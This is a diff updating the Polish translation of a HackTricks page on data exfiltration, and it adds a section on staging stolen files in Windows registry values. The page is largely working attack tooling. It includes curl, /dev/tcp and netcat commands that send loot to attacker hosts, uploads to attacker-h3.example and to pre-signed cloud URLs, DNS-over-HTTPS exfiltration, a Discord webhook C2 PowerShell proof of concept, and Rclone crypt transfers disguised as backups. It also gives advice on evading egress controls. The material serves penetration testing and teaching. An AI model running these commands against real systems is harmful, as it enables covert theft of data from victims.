@@ -1,19 +1,19 @@
-# Eksfiltracja
+# <span class="translation-source-anchor" id="exfiltration"></span>Eksfiltracja
 
 {{#include ../banners/hacktricks-training.md}}
 
 > [!TIP]
-> Aby zobaczyć przykład kompleksowego procesu umieszczania łupów w `C:\Users\Public` i eksfiltracji ich za pomocą Rclone w celu naśladowania legalnych kopii zapasowych, zapoznaj się z poniższym przebiegiem.
+> Przykład kompleksowego procesu umieszczania skradzionych danych w `C:\Users\Public` i eksfiltracji ich za pomocą Rclone, tak by przypominała ona legalne kopie zapasowe, znajdziesz w poniższym opisie.
 
 {{#ref}}
 ../windows-hardening/windows-local-privilege-escalation/dll-hijacking/advanced-html-staged-dll-sideloading.md
 {{#endref}}
 
-## Często umieszczane na białej liście domeny do eksfiltracji informacji
+## <span class="translation-source-anchor" id="commonly-whitelisted-domains-to-exfiltrate-information"></span>Popularne domeny umieszczane na białej liście, przez które można eksfiltrować informacje
 
-Sprawdź [https://lots-project.com/](https://lots-project.com/), aby znaleźć często umieszczane na białej liście domeny, które można wykorzystać w niewłaściwy sposób.
+Sprawdź [https://lots-project.com/](https://lots-project.com/), aby znaleźć popularne domeny umieszczane na białej liście, które można wykorzystać do nadużyć
 
-## Kopiuj\&wklej Base64
+## <span class="translation-source-anchor" id="copypaste-base64"></span>Kopiuj\&Wklej Base64
 
 **Linux**
 
@@ -57,11 +57,11 @@ Start-BitsTransfer -Source $url -Destination $output
 Start-BitsTransfer -Source $url -Destination $output -Asynchronous
 ```
 
-### Przesyłanie plików
+### <span class="translation-source-anchor" id="upload-files"></span>Przesyłanie plików
 
 - [**SimpleHttpServerWithFileUploads**](https://gist.github.com/UniIsland/3346170)
-- [**SimpleHttpServer wyświetlający GET i POST (również nagłówki)**](https://gist.github.com/carlospolop/209ad4ed0e06dd3ad099e2fd0ed73149)
-- Moduł Python [uploadserver](https://pypi.org/project/uploadserver/):
+- [**SimpleHttpServer wyświetlający żądania GET i POST (również nagłówki)**](https://gist.github.com/carlospolop/209ad4ed0e06dd3ad099e2fd0ed73149)
+- Moduł Pythona [uploadserver](https://pypi.org/project/uploadserver/):
 
 ```bash
 # Listen to files
@@ -76,7 +76,7 @@ curl -X POST http://HOST/upload -H -F 'files=@file.txt'
 # curl -X POST http://HOST/upload -H -F 'files=@file.txt' -u hello:world
 ```
 
-### **Serwer HTTPS**
+### <span class="translation-source-anchor" id="https-server"></span>**Serwer HTTPS**
 
 ```python
 # from https://gist.github.com/dergachev/7028596
@@ -121,7 +121,7 @@ if __name__ == "__main__":
 
 ### HTTP/3 / QUIC
 
-Jeśli kontrole egress są dostosowane do inspekcji klasycznego **TCP/443**, ale dopuszczają ruch przez **UDP/443**, wymuszenie **HTTP/3** może przenieść transfer do **QUIC** zamiast TLS-over-TCP. Endpoint atakującego musi natywnie obsługiwać HTTP/3 (na przykład być reverse proxy lub endpointem do przesyłania, który już ogłasza `Alt-Svc: h3`).
+Jeśli reguły kontroli ruchu wychodzącego są dostrojone do inspekcji klasycznego **TCP/443** , ale dopuszczają ruch przez **UDP/443**, wymuszenie użycia **HTTP/3** może przenieść transfer do **QUIC** zamiast TLS przez TCP. Punkt końcowy atakującego musi natywnie obsługiwać HTTP/3 (na przykład odwrotne proxy lub punkt końcowy do przesyłania plików, który już ogłasza `Alt-Svc: h3`).
 
 ```bash
 # Strict: fail if QUIC/H3 is not available
@@ -135,13 +135,13 @@ curl --alt-svc /tmp/altsvc.cache https://attacker-h3.example/
 curl --alt-svc /tmp/altsvc.cache -T loot.7z https://attacker-h3.example/upload
 ```
 
-W artykule badawczym z 2025 r. (QUIC-Exfil) wykazano, że szyfrowane nagłówki QUIC i dynamiczne zmiany adresów mogą utrudniać wykrywanie eksfiltracji na poziomie firewalli w porównaniu z kanałami opartymi na TLS lub DNS. Przedstawiono też metodę wykorzystującą preferowany przez serwer adres, która maskuje eksfiltrację jako migrację połączenia po stronie serwera.<sup>[[9]](#references)</sup>
+W artykule badawczym z 2025 r. (QUIC-Exfil) wykazano, że szyfrowane nagłówki QUIC i dynamiczne zmiany adresów mogą utrudniać wykrywanie eksfiltracji na poziomie zapory bardziej niż kanały oparte na TLS lub DNS, oraz zaprezentowano metodę wykorzystującą preferowany adres serwera, która maskuje eksfiltrację jako migrację połączenia po stronie serwera.<sup>[[9]](#references)</sup>
 
-### Wstępnie podpisane / delegowane przesyłanie do magazynu obiektowego
+### <span class="translation-source-anchor" id="pre-signed--delegated-object-storage-uploads"></span>Przesyłanie obiektów do magazynu z użyciem wstępnie podpisanych lub delegowanych adresów
 
-Jeśli możesz wygenerować lub uzyskać krótkotrwały **signed URL**, ofiara potrzebuje tylko standardowego klienta HTTPS. Nie trzeba instalować na hoście cloud SDK ani przechowywać na nim długotrwałych danych uwierzytelniających.<sup>[[8]](#references)</sup> Taki ruch może też przypominać typowy ruch do magazynu obiektowego.
+Jeśli można wygenerować lub uzyskać krótkotrwały **podpisany adres URL**, ofiara potrzebuje jedynie standardowego klienta HTTPS. Dzięki temu nie trzeba instalować na hoście zestawów SDK usług chmurowych ani używać długotrwałych poświadczeń.<sup>[[8]](#references)</sup> Takie działanie może też wtapiać się w typowy ruch związany z magazynem obiektowym.
 
-**Linux / macOS (AWS S3 pre-signed `PUT`)**
+**Linux / macOS (wstępnie podpisane `PUT` do AWS S3)**
 
 ```bash
 curl -X PUT -T loot.7z \
@@ -149,7 +149,7 @@ curl -X PUT -T loot.7z \
   'https://bucket.s3.amazonaws.com/case123/loot.7z?<presigned-query>'
 ```
 
-**Windows PowerShell (AWS S3 `PUT` z wstępnym podpisem)**
+**Windows PowerShell (wstępnie podpisane `PUT` do AWS S3)**
 
 ```powershell
 Invoke-WebRequest -Method Put -InFile .\loot.7z `
@@ -157,7 +157,7 @@ Invoke-WebRequest -Method Put -InFile .\loot.7z `
   -Uri $presignedUrl
 ```
 
-**Azure Blob SAS URL**
+**Adres URL SAS usługi Azure Blob**
 
 ```bash
 curl -X PUT --data-binary @loot.7z \
@@ -167,14 +167,14 @@ curl -X PUT --data-binary @loot.7z \
 ```
 
 Notes:
-- Pre-signed URLs / SAS tokens zwykle ograniczają **ścieżkę**, **metodę HTTP** i **czas wygaśnięcia**.<sup>[[8]](#references)[[10]](#references)</sup>
-- W przypadku Azure Blob `Put Blob` nagłówek `x-ms-blob-type: BlockBlob` jest wymagany.<sup>[[10]](#references)</sup>
-- Ten wzorzec dobrze sprawdza się z `curl`, `Invoke-WebRequest` lub dowolnym niestandardowym implantem, który może wysłać surowe żądanie HTTPS `PUT`.
+- Wstępnie podpisane adresy URL / tokeny SAS zwykle określają zakres **ścieżki**, **metody HTTP** i **czasu wygaśnięcia**.<sup>[[8]](#references)[[10]](#references)</sup>
+- W przypadku usługi Azure Blob `Put Blob` nagłówek `x-ms-blob-type: BlockBlob` jest wymagany.<sup>[[10]](#references)</sup>
+- Ten wzorzec dobrze sprawdza się z `curl`, `Invoke-WebRequest` lub dowolnym niestandardowym implantem, który potrafi wysłać surowe żądanie HTTPS `PUT`.
 
 ### goshs
 
 [goshs](https://github.com/patrickhener/goshs) to jednoplikowy zamiennik `python3 -m http.server`.<sup>[[4]](#references)</sup>
-Obsługuje przesyłanie i pobieranie plików, WebDAV, SFTP, SMB, TLS, uwierzytelnianie, linki do udostępniania oraz funkcje współpracy OOB (DNS, SMTP, przechwytywanie hashy NTLM).<sup>[[4]](#references)</sup>
+Obsługuje przesyłanie i pobieranie plików, WebDAV, SFTP, SMB, TLS, uwierzytelnianie, linki do udostępniania oraz funkcje współpracy OOB (DNS, SMTP, przechwytywanie skrótów NTLM).<sup>[[4]](#references)</sup>
 
 ```bash
 # Serve current directory on port 8000
@@ -205,16 +205,16 @@ goshs -smtp -smtp-domain [REDACTED]
 goshs -tunnel
 ```
 
-## Webhooks (Discord/Slack/Teams) dla C2 i eksfiltracji danych
+## <span class="translation-source-anchor" id="webhooks-discordslackteams-for-c2--data-exfiltration"></span>Webhooki (Discord/Slack/Teams) do C2 i eksfiltracji danych
 
-Webhooki to punkty końcowe HTTPS umożliwiające wyłącznie zapis, które przyjmują JSON oraz opcjonalne części plikowe. Zwykle są dozwolone w zaufanych domenach SaaS i nie wymagają OAuth ani kluczy API, dzięki czemu nadają się do beaconingu i eksfiltracji przy niewielkich utrudnieniach.<sup>[[5]](#references)[[6]](#references)</sup>
+Webhooki to tylko do zapisu punkty końcowe HTTPS, które przyjmują JSON i opcjonalne części plikowe. Często są dozwolone w przypadku zaufanych domen SaaS i nie wymagają kluczy OAuth/API, co czyni je przydatnymi do beaconingu i eksfiltracji bez zbędnych utrudnień.<sup>[[5]](#references)[[6]](#references)</sup>
 
-Kluczowe założenia:
-- Endpoint: Discord używa https://discord.com/api/webhooks/<id>/<token>
-- Wysyłaj POST multipart/form-data z częścią o nazwie payload_json zawierającą {"content":"..."} oraz opcjonalnymi częściami plikowymi o nazwie file.
-- Schemat pętli operatora: okresowy beacon -> rekonesans katalogów -> ukierunkowana eksfiltracja plików -> zrzut z rekonesansu -> uśpienie. HTTP 204 NoContent/200 OK potwierdzają dostarczenie.
+Najważniejsze informacje:
+- Punkt końcowy: Discord używa https://discord.com/api/webhooks/<id>/<token>
+- Wyślij żądanie POST typu multipart/form-data z częścią o nazwie payload_json zawierającą {"content":"..."} i opcjonalnymi częściami plikowymi o nazwie file.
+- Schemat działania operatora: okresowy beacon -> rozpoznanie katalogów -> ukierunkowana eksfiltracja plików -> zrzut z rozpoznania -> uśpienie. Odpowiedź HTTP 204 NoContent/200 OK potwierdza dostarczenie.
 
-PowerShell PoC (Discord):
+PoC w PowerShell (Discord):
 
 ```powershell
 # 1) Configure webhook and optional target file
@@ -284,34 +284,58 @@ while ($true) {
 }
 ```
 
-Uwagi:
-- Podobne wzorce dotyczą innych platform do współpracy (Slack/Teams) korzystających z incoming webhooks; odpowiednio dostosuj URL i schemat JSON.
-- Informacje o artefaktach cache Discord Desktop i odzyskiwaniu danych z webhook/API na potrzeby DFIR znajdziesz na powiązanej stronie poniżej.<sup>[[7]](#references)</sup>
+Notes:
+- Podobne schematy można stosować na innych platformach współpracy (Slack/Teams), używając ich przychodzących webhooków; odpowiednio dostosuj adres URL i schemat JSON.
+- Informacje o analizie artefaktów pamięci podręcznej Discord Desktop na potrzeby DFIR oraz odzyskiwaniu webhooków/API znajdziesz na powiązanej stronie poniżej.<sup>[[7]](#references)</sup>
 
 {{#ref}}
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/discord-cache-forensics.md
 {{#endref}}
 
-## Artefakty rejestru jako kanał zwrotny
+## <span class="translation-source-anchor" id="registry-artifacts-as-a-return-channel"></span>Artefakty rejestru jako kanał zwrotny
 
-Gdy kod jest już wykonywany w workerze kompilacji lub dokumentacji i może uwierzytelnić się w rejestrze pakietów, sam rejestr może służyć jako kanał zwrotny. W przykładach GemStuffer jeden payload utworzył **nowy gem** z pobranymi plikami odpowiedzi i próbował opublikować go za pośrednictwem `/api/v1/gems` w RubyGems; inny zapisał pobraną odpowiedź w `README.md`, usunął loader `.yardopts` i próbował opublikować **nową wersję tego samego gema**. Różni się to od hooka uruchamianego podczas instalacji i wymaga prawidłowych poświadczeń do publikowania oraz dostępu wychodzącego do rejestru.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+Gdy kod jest już wykonywany w procesie kompilacji lub w procesie obsługi dokumentacji i może uwierzytelnić się w rejestrze pakietów, sam rejestr może służyć jako kanał zwrotny. W przykładach GemStuffer jeden ładunek utworzył **nowy gem** z pobranymi plikami odpowiedzi i próbował przesłać go za pośrednictwem RubyGems do `/api/v1/gems`; inny zapisał pobraną odpowiedź w pliku `README.md`, usunął moduł ładujący `.yardopts`, i próbował opublikować **nową wersję tego samego gema**. Różni się to od haka uruchamianego podczas instalacji i wymaga prawidłowych danych uwierzytelniających do publikowania oraz dostępu wychodzącego do rejestru.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
 
-Drugi wariant wykorzystywał **konfigurację webhooka rejestru jako magazyn**, a nie jako callback wychodzący. Odpowiedź była kompresowana za pomocą zlib, kodowana w formacie URL-safe Base64, pozbawiana paddingu i dzielona na ponumerowane segmenty URL o długości najwyżej 220 znaków. Klucz z uprawnieniami do zarządzania webhookami pozwala użyć `POST /api/v1/web_hooks`, który przyjmuje `gem_name` i `url`; `GET /api/v1/web_hooks.json` wyświetla zapisane URL-e na danym koncie. Ponumerowane segmenty wraz ze znacznikiem końca umożliwiają uprawnionemu odbiorcy odtworzenie danych. Host `example.com` w przykładzie był jedynie placeholderem w zapisanej wartości, a nie dowodem na działający endpoint C2 ani pomyślne dostarczenie danych.<sup>[[13]](#references)[[14]](#references)</sup>
+Drugi wariant wykorzystywał **konfigurację webhooków rejestru jako magazyn**, a nie jako wywołanie zwrotne na zewnątrz. Odpowiedź kompresowano za pomocą zlib, kodowano w Base64 bezpiecznym dla adresów URL, usuwano dopełnienie i dzielono na numerowane segmenty adresu URL o długości najwyżej 220 znaków. Klucz z uprawnieniami do zarządzania webhookami umożliwia wysłanie żądania `POST /api/v1/web_hooks` z polami `gem_name` i `url`; `GET /api/v1/web_hooks.json` wyświetla zapisane adresy URL tego konta. Numerowane segmenty wraz ze znacznikiem końca pozwalają uprawnionemu odbiorcy odtworzyć dane. Host `example.com` w przykładzie był tylko symbolem zastępczym w zapisanej wartości, a nie dowodem na działający punkt końcowy C2 ani skuteczne dostarczenie.<sup>[[13]](#references)[[14]](#references)</sup>
 
 ```text
 POST /api/v1/web_hooks   gem_name=<owned-gem>&url=https://example.com/A000/<chunk>/
 GET  /api/v1/web_hooks.json   # read stored URLs using the same account's key
 ```
 
-W przypadku początkowej [ścieżki wykonywania YARD `.yardopts`](../pentesting-web/dependency-confusion.md#related-pattern-package-controlled-documentation-builds) kanał registry jest możliwy dopiero po wykonaniu. Udane `POST` lub późniejszy dostępny do odczytu artefakt należy zaobserwować osobno; przytoczone przykłady pokazują głównie próby publikacji i rejestracji.<sup>[[12]](#references)[[13]](#references)</sup>
+W przypadku początkowej [ścieżki wykonania YARD `.yardopts`](../pentesting-web/dependency-confusion.md#related-pattern-package-controlled-documentation-builds) kanał rejestru jest jedynie możliwością po wykonaniu. Należy osobno zaobserwować udane żądanie `POST` lub późniejszy możliwy do odczytania artefakt; przytoczone przykłady pokazują głównie próby publikacji i rejestracji.<sup>[[12]](#references)[[13]](#references)</sup>
 
-## Rclone (eksfiltracja do chmury/magazynu obiektów)
+## <span class="translation-source-anchor" id="windows-registry-values-for-staging-and-return"></span>Wartości rejestru systemu Windows do przechowywania i zwracania danych
 
-Współcześni operatorzy często **stagingują loot lokalnie**, a następnie używają [Rclone](https://rclone.org/), aby transfer wyglądał jak zwykłe zadanie backupu lub synchronizacji. Praktyczny schemat obejmuje:
+Przy możliwości wykonania kodu na hoście z systemem Windows i uprawnieniach do zapisu klucza HKLM zawartość plików można przechowywać w wartościach `REG_SZ` zamiast w osobnych plikach. W opisanym przepływie pracy PowerShell wybierał do 40 plików na podstawie rozszerzenia i rozmiaru, kodował je w Base64, a następnie zapisywał oryginalną ścieżkę i zakodowaną zawartość każdego z nich w ponumerowanej wartości pod `HKLM:\SOFTWARE`. Zapisywał również wartość licznika. To **lokalne przechowywanie**, a nie eksfiltracja za pośrednictwem samego rejestru; raport opisuje osobne kopie SMB i wysyłanie przez HTTP.<sup>[[15]](#references)</sup>
 
-1. Zwykły remote (`s3`, `webdav`, `drive`, `mega`, ...)
-2. Wrapper `crypt`, dzięki któremu **zawartość i nazwy plików są szyfrowane po stronie klienta**
-3. Opcjonalny wrapper `chunker`, jeśli dostawca narzuca limity rozmiaru obiektów lub chcesz przesyłać mniejsze jednostki
+Ten sam raport opisuje odrębną próbę pozyskania danych uwierzytelniających z kopii zapasowej, przeprowadzoną za pomocą DCOM/CIM i wykorzystującą Remote Registry do zwrócenia wyników z `HKLM\SOFTWARE\VC31`. Jej wynik był nieznany. Poniższy skrócony przykład ilustruje schemat przechowywania plików finansowych, a nie tę wcześniejszą ścieżkę zwracania danych.<sup>[[15]](#references)</sup>
+
+```powershell
+$files = Get-ChildItem '<share>' -Recurse -File | Where-Object {
+    $_.Length -gt 0 -and $_.Length -lt 700KB -and
+    $_.Extension -match '\.(txt|csv|xls|xlsx|pdf|docx)$'
+} | Select-Object -First 40
+$n = 0
+foreach ($f in $files) {
+    $n++
+    $b64 = [Convert]::ToBase64String([IO.File]::ReadAllBytes($f.FullName))
+    if ($b64.Length -lt 900000) {
+        New-ItemProperty -Path HKLM:\SOFTWARE -Name ('FIN{0:D3}' -f $n) -Value ($f.FullName + '|' + $b64) -PropertyType String -Force | Out-Null
+    }
+}
+New-ItemProperty -Path HKLM:\SOFTWARE -Name FINCOUNT -Value $n -PropertyType String -Force | Out-Null
+```
+
+Nazwy wartości są dowolne. W tym schemacie licznik jest zwiększany **przed** sprawdzeniem rozmiaru po kodowaniu. W opisanym skrypcie błędy zapisu były również pomijane. Dlatego `FINCOUNT` odnotowuje pliki wzięte pod uwagę, a niekoniecznie zapisane wartości; sprawdź, które wartości rzeczywiście istnieją.<sup>[[15]](#references)</sup> W przypadku innej ścieżki zwracania danych zobacz [pobieranie wyników WMI za pomocą Impacket](../windows-hardening/lateral-movement/wmiexec.md#impacket-wmi-output-retrieval).
+
+## <span class="translation-source-anchor" id="rclone-cloudobject-storage-exfiltration"></span>Rclone (eksfiltracja do chmury/magazynu obiektowego)
+
+Współcześni operatorzy często **przechowują skradzione dane lokalnie** , a następnie używają [Rclone](https://rclone.org/), aby transfer wyglądał jak zwykłe zadanie tworzenia kopii zapasowej lub synchronizacji. Praktyczny schemat wygląda następująco:
+
+1. Zwykły zdalny magazyn (`s3`, `webdav`, `drive`, `mega`, ...)
+2. Warstwa `crypt`, dzięki której **zawartość i nazwy plików są szyfrowane po stronie klienta**
+3. Opcjonalna warstwa `chunker`, jeśli dostawca narzuca limity rozmiaru obiektów lub chcesz przesyłać mniejsze porcje danych
 
 ```bash
 # 1) Create the storage backend remote (interactive)
@@ -329,11 +353,11 @@ rclone copy /loot secret:$(hostname)-$(date +%F) \
 # If you created the chunker wrapper, upload to overlay:... instead
 ```
 
-Uwagi:
+Notes:
 - `crypt` może szyfrować zarówno zawartość plików, jak i ich nazwy.<sup>[[3]](#references)</sup>
-- `chunker` w sposób przezroczysty dzieli duże pliki i składa je ponownie podczas pobierania.<sup>[[11]](#references)</sup>
-- `rclone.conf` przechowuje sekrety `crypt` w **zaciemnionej** formie, która nie zapewnia silnej ochrony danych w spoczynku.<sup>[[3]](#references)</sup> W przypadku krótkotrwałych operacji używaj dedykowanej konfiguracji tymczasowej i usuń ją po zakończeniu. Jeśli musisz zachować ją dłużej, wybierz szyfrowaną obsługę konfiguracji (`RCLONE_CONFIG_PASS` / `--password-command`), zamiast pozostawiać nieszyfrowany `rclone.conf` na dysku.<sup>[[11]](#references)</sup>
-- Jeśli cel już synchronizuje **OneDrive**, **Google Drive** lub **Dropbox**, skopiowanie loot do synchronizowanego katalogu może wykorzystać zatwierdzonego już klienta zamiast instalować nowy plik binarny do transferu.
+- `chunker` przejrzyście dzieli duże pliki i składa je ponownie podczas pobierania.<sup>[[11]](#references)</sup>
+- `rclone.conf` przechowuje klucze `crypt` w formie **zaciemnionej** , co nie zapewnia silnej ochrony danych w spoczynku.<sup>[[3]](#references)</sup> W przypadku krótkotrwałych operacji używaj osobnego, tymczasowego pliku konfiguracyjnego i usuń go po zakończeniu. Jeśli musisz przechowywać go dłużej, wybierz szyfrowaną obsługę konfiguracji (`RCLONE_CONFIG_PASS` / `--password-command`), zamiast pozostawiać na dysku zwykły plik `rclone.conf`.<sup>[[11]](#references)</sup>
+- Jeśli na celu już synchronizuje się **OneDrive**, **Google Drive** lub **Dropbox**, skopiowanie skradzionych danych do synchronizowanego katalogu może wykorzystać już zatwierdzonego klienta zamiast instalować nowe narzędzie do transferu.
 
 {{#ref}}
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/local-cloud-storage.md
@@ -341,21 +365,21 @@ Uwagi:
 
 ## FTP
 
-### Serwer FTP (python)
+### <span class="translation-source-anchor" id="ftp-server-python"></span>Serwer FTP (Python)
 
 ```bash
 pip3 install pyftpdlib
 python3 -m pyftpdlib -p 21
 ```
 
-### Serwer FTP (NodeJS)
+### <span class="translation-source-anchor" id="ftp-server-nodejs"></span>Serwer FTP (NodeJS)
 
 ```
 sudo npm install -g ftp-srv --save
 ftp-srv ftp://0.0.0.0:9876 --root /tmp
 ```
 
-### Serwer FTP (pure-ftp)
+### <span class="translation-source-anchor" id="ftp-server-pure-ftp"></span>Serwer FTP (pure-ftp)
 
 ```bash
 apt-get update && apt-get install pure-ftp
@@ -375,7 +399,7 @@ chown -R ftpuser:ftpgroup /ftphome/
 /etc/init.d/pure-ftpd restart
 ```
 
-### **Windows** klient
+### <span class="translation-source-anchor" id="windows-client"></span>Klient **Windows**
 
 ```bash
 #Work well with python. With pure-ftp use fusr:ftp
@@ -399,7 +423,7 @@ kali_op2> smbserver.py -smb2support name /path/folder # Share a folder
 impacket-smbserver -smb2support -user test -password test test `pwd`
 ```
 
-Lub utwórz udział SMB **za pomocą Samby**:
+Albo utwórz udział SMB **za pomocą Samby**:
 
 ```bash
 apt-get install samba
@@ -427,7 +451,7 @@ WindPS-2> cd new_disk:
 ```
 
 ### goshs
-[goshs](https://github.com/patrickhener/goshs) to alternatywa w postaci pojedynczego pliku binarnego, która udostępnia pliki przez SMB i przechwytuje hashe NTLM od łączących się klientów.<sup>[[4]](#references)</sup>
+[goshs](https://github.com/patrickhener/goshs) to alternatywa w postaci pojedynczego pliku binarnego, która udostępnia pliki przez SMB i przechwytuje skróty NTLM od łączących się klientów.<sup>[[4]](#references)</sup>
 
 ```bash
 # Start SMB server with NTLM hash capture
@@ -447,7 +471,7 @@ scp <username>@<Attacker_IP>:<directory>/<filename>
 
 ## SSHFS
 
-Jeśli ofiara ma SSH, atakujący może zamontować katalog z komputera ofiary na swoim komputerze.
+Jeśli ofiara ma SSH, atakujący może zamontować katalog z maszyny ofiary na swojej maszynie.
 
 ```bash
 sudo apt-get install sshfs
@@ -464,14 +488,14 @@ nc -vn <IP> 4444 < exfil_file
 
 ## /dev/tcp
 
-### Pobieranie pliku z ofiary
+### <span class="translation-source-anchor" id="download-file-from-victim"></span>Pobierz plik od ofiary
 
 ```bash
 nc -lvnp 80 > file #Inside attacker
 cat /path/file > /dev/tcp/10.10.10.10/80 #Inside victim
 ```
 
-### Prześlij plik ofierze
+### <span class="translation-source-anchor" id="upload-file-to-victim"></span>Prześlij plik do ofiary
 
 ```bash
 nc -w5 -lvnp 80 < file_to_send.txt # Inside attacker
@@ -502,9 +526,9 @@ def process_packet(pkt):
 sniff(iface="tun0", prn=process_packet)
 ```
 
-## DNS over HTTPS (DoH)
+## <span class="translation-source-anchor" id="dns-over-https-doh"></span>DNS przez HTTPS (DoH)
 
-Jeśli klasyczny DNS przez UDP/53 generuje dużo ruchu lub jest blokowany, ale ruch wychodzący HTTPS jest zasadniczo dozwolony, typowy schemat eksfiltracji w etykietach DNS można opakować w żądania **DoH** do publicznego resolvera. Każda etykieta powinna być znacznie krótsza niż limit DNS wynoszący 63 bajty. Używaj alfabetu bezpiecznego dla DNS, takiego jak Base32.
+Jeśli klasyczny DNS przez UDP/53 generuje dużo ruchu lub jest blokowany, ale ruch wychodzący HTTPS jest szeroko dozwolony, typowy wzorzec eksfiltracji przez etykiety DNS można osadzić w żądaniach **DoH** do publicznego resolvera. Każda etykieta powinna być znacznie krótsza niż limit DNS wynoszący 63 bajty; użyj alfabetu bezpiecznego dla DNS, takiego jak Base32.
 
 ```bash
 # Encode -> split into DNS-safe labels -> send via DoH
@@ -519,11 +543,11 @@ base32 -w0 /tmp/loot.bin | tr -d '=' | tr 'A-Z' 'a-z' | fold -w32 | \
 
 Na autorytatywnym serwerze DNS dla `exf.attacker.tld` posortuj zapytania według prefiksu liczbowego i odtwórz strumień Base32. Dzięki temu transmisja odbywa się przez HTTPS do resolvera, a nie przez klasyczny DNS UDP/53.<sup>[[2]](#references)</sup>
 
-Narzędzia do pełnych, dwukierunkowych tuneli DNS (`iodine`, `dnscat2` itd.) znajdziesz na [stronie o tunelowaniu](tunneling-and-port-forwarding.md).
+Informacje o narzędziach do pełnych dwukierunkowych tuneli DNS (`iodine`, `dnscat2` itp.) znajdziesz na [stronie poświęconej tunelowaniu](tunneling-and-port-forwarding.md).
 
 ## **SMTP**
 
-Jeśli możesz wysyłać dane do serwera SMTP, możesz utworzyć serwer SMTP do odbierania danych za pomocą Pythona:
+Jeśli możesz wysyłać dane do serwera SMTP, możesz utworzyć serwer SMTP odbierający dane za pomocą Pythona:
 
 ```bash
 sudo python -m smtpd -n -c DebuggingServer :25
@@ -531,15 +555,15 @@ sudo python -m smtpd -n -c DebuggingServer :25
 
 ### goshs
 
-[goshs](https://github.com/patrickhener/goshs) może szybko uruchomić serwer SMTP, aby przechwytywać callbacki e-mail w scenariuszach eksfiltracji OOB.<sup>[[4]](#references)</sup>
+[goshs](https://github.com/patrickhener/goshs) może uruchomić szybki serwer SMTP do przechwytywania wywołań zwrotnych e-maili w scenariuszach eksfiltracji OOB.<sup>[[4]](#references)</sup>
 
 ```bash
 # Start SMTP callback server
 goshs -smtp -smtp-domain [REDACTED]
 ```
 
-Otrzymane wiadomości e-mail i callbacki są wyświetlane bezpośrednio w wyjściu terminala.
-Można połączyć z serwerem callbacków DNS, aby uzyskać pełne pokrycie OOB:
+Odebrane e-maile i wywołania zwrotne są wyświetlane bezpośrednio w terminalu.
+Można połączyć go z serwerem wywołań zwrotnych DNS, aby uzyskać pełną obsługę OOB:
 
 ```bash
 # DNS + SMTP combined
@@ -566,7 +590,7 @@ pip install ptftpd
 ptftpd -p 69 tap0 . # ptftp -p <PORT> <IFACE> <FOLDER>
 ```
 
-W systemie **ofiary** połącz się z serwerem Kali:
+Na **komputerze ofiary** połącz się z serwerem Kali:
 
 ```bash
 tftp -i <KALI-IP> get nc.exe
@@ -622,7 +646,7 @@ cscript wget.vbs http://10.11.0.5/evil.exe evil.exe
 
 ## Debug.exe
 
-Program `debug.exe` umożliwia nie tylko inspekcję plików binarnych, ale także **odtworzenie ich z hex**. Oznacza to, że po podaniu hex pliku binarnego `debug.exe` może wygenerować ten plik. Należy jednak pamiętać, że debug.exe ma **ograniczenie: może składać pliki o rozmiarze do 64 kb**.<sup>[[1]](#references)</sup>
+Program `debug.exe` pozwala nie tylko na inspekcję plików binarnych, ale także **umożliwia ich odtworzenie z zapisu szesnastkowego**. Oznacza to, że po podaniu zapisu szesnastkowego pliku binarnego `debug.exe` może wygenerować plik binarny. Należy jednak pamiętać, że debug.exe ma **ograniczenie: może tworzyć pliki o rozmiarze do 64 KB**.<sup>[[1]](#references)</sup>
 
 ```bash
 # Reduce the size
@@ -630,23 +654,24 @@ upx -9 nc.exe
 wine exe2bat.exe nc.exe nc.txt
 ```
 
-Następnie skopiuj i wklej tekst do windows-shell, a zostanie utworzony plik o nazwie nc.exe.
+Następnie skopiuj tekst i wklej go do powłoki systemu Windows. Zostanie utworzony plik o nazwie nc.exe.
 
 ## <span class="translation-source-anchor" id="references"></span>Źródła
 
-- [1] [Przesyłanie plików do Windows](https://chryzsh.gitbooks.io/pentestbook/content/transfering_files_to_windows.html)
-- [2] [Publiczny DNS Google - DNS-over-HTTPS (DoH)](https://developers.google.com/speed/public-dns/docs/doh)
-- [3] [Backend `crypt` w Rclone](https://rclone.org/crypt/)
+- [1] [Przesyłanie plików do systemu Windows](https://chryzsh.gitbooks.io/pentestbook/content/transfering_files_to_windows.html)
+- [2] [Publiczny DNS Google — DNS-over-HTTPS (DoH)](https://developers.google.com/speed/public-dns/docs/doh)
+- [3] [Backend `crypt` narzędzia Rclone](https://rclone.org/crypt/)
 - [4] [goshs](https://github.com/patrickhener/goshs)
 - [5] [Discord jako C2 i pozostawione ślady w pamięci podręcznej](https://www.pentestpartners.com/security-blog/discord-as-a-c2-and-the-cached-evidence-left-behind/)
-- [6] [Discord Webhooks – Execute Webhook](https://discord.com/developers/docs/resources/webhook#execute-webhook)
-- [7] [Zestaw narzędzi kryminalistycznych Discord (parser cache)](https://github.com/jwdfir/discord_cache_parser)
-- [8] [Przesyłanie obiektów za pomocą wstępnie podpisanych adresów URL - Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
-- [9] [QUIC-Exfil: Wykorzystanie funkcji Server Preferred Address w QUIC do przeprowadzania ataków eksfiltracji danych](https://arxiv.org/abs/2505.05292)
-- [10] [Put Blob (REST API) - Azure Storage](https://learn.microsoft.com/en-us/rest/api/storageservices/put-blob)
+- [6] [Webhooki Discorda — wykonywanie webhooka](https://discord.com/developers/docs/resources/webhook#execute-webhook)
+- [7] [Discord Forensic Suite (parser pamięci podręcznej)](https://github.com/jwdfir/discord_cache_parser)
+- [8] [Przesyłanie obiektów za pomocą podpisanych wstępnie adresów URL — Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
+- [9] [QUIC-Exfil: wykorzystanie funkcji Server Preferred Address protokołu QUIC do przeprowadzania ataków eksfiltracji danych](https://arxiv.org/abs/2505.05292)
+- [10] [Put Blob (interfejs API REST) – Azure Storage](https://learn.microsoft.com/en-us/rest/api/storageservices/put-blob)
 - [11] [Dokumentacja Rclone](https://rclone.org/docs/#configuration-encryption)
 - [12] [RubyHack – analiza RubyGems i RubyDoc](https://www.rubyhack.ai/)
 - [13] [Badania nad bezpieczeństwem JFrog – analiza GemStuffer](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
